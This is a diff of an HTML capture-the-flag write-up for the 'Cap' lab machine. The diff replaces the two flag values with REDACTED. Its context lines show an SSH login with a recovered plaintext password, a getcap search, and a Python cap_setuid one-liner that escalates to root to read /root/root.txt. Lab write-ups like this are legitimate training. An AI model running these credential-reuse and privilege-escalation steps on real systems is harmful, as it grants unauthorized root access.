@@ -64,7 +64,7 @@ strings cap0.pcap | grep -iE &#x27;USER|PASS&#x27;</pre>
 <p>The creds work over SSH (they also work over FTP — same local account). user.txt is in the home directory, no detour needed.</p>
 <pre class="cmd" data-cmd="sshpass -p &#x27;Buck3tH4TF0RM3!&#x27; ssh nathan@10.129.156.253 &#x27;cat ~/user.txt&#x27;">sshpass -p &#x27;Buck3tH4TF0RM3!&#x27; ssh nathan@10.129.156.253 &#x27;cat ~/user.txt&#x27;</pre>
 <figure><img src="/assets/shots/cap/04-user.png" alt="First proof of ownership." loading="lazy"><figcaption>First proof of ownership.</figcaption></figure>
-<div class="flagbox"><div class="lab">FLAG</div><div class="val">ee255326af06a65ed4cc7b2088aa983a</div></div>
+<div class="flagbox"><div class="lab">FLAG</div><div class="val">REDACTED</div></div>
 </section><section id="privesc" class="reveal">
 <h2><span class="idx">05</span>The box is named Cap for a reason</h2>
 <p>getcap -r / answers immediately: /usr/bin/python3.8 carries cap_setuid. A setuid-capable interpreter is a root shell with extra steps — one line, no compiler, no GTFOBins gymnastics beyond the standard os.setuid(0).</p>
@@ -72,7 +72,7 @@ strings cap0.pcap | grep -iE &#x27;USER|PASS&#x27;</pre>
 /usr/bin/python3.8 -c &#x27;import os; os.setuid(0); os.system(&quot;cat /root/root.txt&quot;)&#x27;">getcap -r / 2&gt;/dev/null
 /usr/bin/python3.8 -c &#x27;import os; os.setuid(0); os.system(&quot;cat /root/root.txt&quot;)&#x27;</pre>
 <div class="figflow"><figure><img src="/assets/shots/cap/05-getcap.png" alt="Left: the capability list. Right: the one-liner and the second proof." loading="lazy"><figcaption>Left: the capability list. Right: the one-liner and the second proof.</figcaption></figure><figure><img src="/assets/shots/cap/06-root.png" alt="Left: the capability list. Right: the one-liner and the second proof." loading="lazy"><figcaption>Left: the capability list. Right: the one-liner and the second proof.</figcaption></figure></div>
-<div class="flagbox"><div class="lab">FLAG</div><div class="val">3a56b3519a82e75172d1010a24be5561</div></div>
+<div class="flagbox"><div class="lab">FLAG</div><div class="val">REDACTED</div></div>
 <div class="box warn"><div class="bt">Read the box&#x27;s name</div><p>When the machine is called Cap and the privesc is a capability, the hint was in the title. sudo -l was a dead end here — the box never intended sudo.</p></div>
 </section><section id="wrap" class="reveal">
 <h2><span class="idx">06</span>Closing the loop</h2>
